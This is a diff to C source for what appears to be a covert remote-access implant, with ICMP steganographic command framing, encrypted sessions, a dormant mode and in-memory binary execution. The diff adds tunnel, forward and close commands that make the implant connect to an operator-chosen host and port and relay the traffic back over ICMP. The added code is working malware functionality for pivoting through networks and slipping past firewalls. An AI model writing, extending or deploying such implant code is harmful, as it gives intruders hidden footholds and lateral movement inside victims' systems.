@@ -121,6 +121,9 @@ typedef struct {
 #define VERB_CMD_HELLO    'H'
 #define VERB_CMD_ACTIVATE 'A'
 #define VERB_CMD_MEMEXEC  'M'
+#define VERB_CMD_TUNNEL   'T'
+#define VERB_CMD_FORWARD  'F'
+#define VERB_CMD_TCLOSE   'C'
 
 #define VERB_RPL_ACK    0x80
 #define VERB_RPL_DATA   0x81
@@ -170,6 +173,9 @@ static uint16_t g_stego_id;
 static uint32_t g_daedalus_addr;
 static uint16_t g_stego_seq;
 static int      g_stego_sending;
+
+/* TCP tunnel state */
+static int g_tunnel_fd = -1;
 
 /* ECDH session state */
 static unsigned char g_session_key[32];
@@ -922,6 +928,36 @@ static int memfd_exec(const unsigned char *bin, int bin_len, int debug) {
 #endif
 
 /* ================================================================
+ *  TCP TUNNEL — connect + relay via ICMP
+ * ================================================================ */
+
+#ifndef _WIN32
+static int tcp_connect(const char *host, int port) {
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family = AF_INET;
+    sa.sin_port = htons((uint16_t)port);
+    if (inet_pton(AF_INET, host, &sa.sin_addr) != 1) return -1;
+    int fd = socket(AF_INET, SOCK_STREAM, 0);
+    if (fd < 0) return -1;
+    fcntl(fd, F_SETFL, O_NONBLOCK);
+    int rc = connect(fd, (struct sockaddr *)&sa, sizeof(sa));
+    if (rc == 0) return fd;
+    if (errno != EINPROGRESS) { close(fd); return -1; }
+    fd_set wfds;
+    FD_ZERO(&wfds);
+    FD_SET(fd, &wfds);
+    struct timeval tv = {5, 0};
+    if (select(fd + 1, NULL, &wfds, NULL, &tv) <= 0) { close(fd); return -1; }
+    int err = 0;
+    socklen_t el = sizeof(err);
+    getsockopt(fd, SOL_SOCKET, SO_ERROR, &err, &el);
+    if (err) { close(fd); return -1; }
+    return fd;
+}
+#endif
+
+/* ================================================================
  *  FAST MODE — encrypted protocol
  * ================================================================ */
 
@@ -1061,6 +1097,45 @@ static int handle_fast(const unsigned char *cmd, int cmd_len, int debug,
         }
 #else
         return build_reply(reply, VERB_RPL_ERR, NULL, 0);
+#endif
+#ifndef _WIN32
+    case VERB_CMD_TUNNEL:
+        if (g_dormant || g_cmdlen == 0)
+            return build_reply(reply, VERB_RPL_ERR, NULL, 0);
+        g_cmdbuf[g_cmdlen] = '\0';
+        if (g_tunnel_fd >= 0) { close(g_tunnel_fd); g_tunnel_fd = -1; }
+        {
+            char *colon = strrchr(g_cmdbuf, ':');
+            if (!colon) { g_cmdlen = 0; return build_reply(reply, VERB_RPL_ERR, NULL, 0); }
+            *colon = '\0';
+            g_tunnel_fd = tcp_connect(g_cmdbuf, atoi(colon + 1));
+            g_cmdlen = 0;
+            if (debug) fprintf(stderr, "[icarus] tunnel %s:%s -> fd %d\n",
+                               g_cmdbuf, colon + 1, g_tunnel_fd);
+        }
+        return build_reply(reply,
+            g_tunnel_fd >= 0 ? VERB_RPL_ACK : VERB_RPL_ERR, NULL, 0);
+    case VERB_CMD_FORWARD:
+        if (g_tunnel_fd < 0)
+            return build_reply(reply, VERB_RPL_ERR, NULL, 0);
+        if (dlen > 0) {
+            if (write(g_tunnel_fd, data, (size_t)dlen) < 0 && errno != EAGAIN)
+                { close(g_tunnel_fd); g_tunnel_fd = -1;
+                  return build_reply(reply, VERB_RPL_EOF, NULL, 0); }
+        }
+        {
+            unsigned char tbuf[FRAME_DATA_MAX];
+            ssize_t tr = read(g_tunnel_fd, tbuf, FRAME_DATA_MAX);
+            if (tr > 0)
+                return build_reply(reply, VERB_RPL_DATA, tbuf, (int)tr);
+            if (tr == 0)
+                { close(g_tunnel_fd); g_tunnel_fd = -1;
+                  return build_reply(reply, VERB_RPL_EOF, NULL, 0); }
+            return build_reply(reply, VERB_RPL_IDLE, NULL, 0);
+        }
+    case VERB_CMD_TCLOSE:
+        if (g_tunnel_fd >= 0) { close(g_tunnel_fd); g_tunnel_fd = -1; }
+        return build_reply(reply, VERB_RPL_ACK, NULL, 0);
 #endif
     default:
         return 0;
